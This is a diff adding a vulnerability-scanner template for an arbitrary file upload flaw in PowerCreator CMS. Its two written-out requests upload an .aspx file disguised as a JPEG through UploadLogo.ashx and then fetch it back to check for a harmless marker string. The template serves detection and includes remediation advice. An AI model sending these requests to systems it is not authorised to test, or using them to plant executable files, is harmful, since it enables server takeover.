@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3182
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /upload/UploadLogo.ashx?fileName=tssvrfy1.aspx
+    Headers: 'Content-Type: multipart/form-data; boundary=TssBoundary7361'
+    PostData: "--TssBoundary7361\r\nContent-Disposition: form-data; name=\"file\"; filename=\"tssvrfy1.aspx\"\r\nContent-Type: image/jpeg\r\n\r\ntsstest123\r\n--TssBoundary7361--\r\n"
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /images/logo/tssvrfy1.aspx
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: PowerCreator-CMS UploadLogo存在任意文件上传
+    Description: |-
+      北京翰博尔信息技术股份有限公司（简称PowerCreator）成立于2003年，是面向全球音视频领域提供软件开发及产品制造的国际化企业。PowerCreator CMS存在任意文件上传漏洞。攻击者可利用该漏洞上传webshell，获得服务器权限。
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：原文请求与回读路径：POST /upload/UploadLogo.ashx?fileName=1.aspx 后文件落在 /images/logo/1.aspx（fileName 参数控制保存文件名，保存名可控=固定回读路径）；回读证据为正文回显上传内容标记 tsstest123（原文上传内容为随机串并直接回读验证）。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: PowerCreator-CMS UploadLogo存在任意文件上传
+  en:
+    Name: PowerCreator-CMS Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: PowerCreator-CMS
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/lemonlove7/wiki/zb2wfeci9zgd9ixv
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
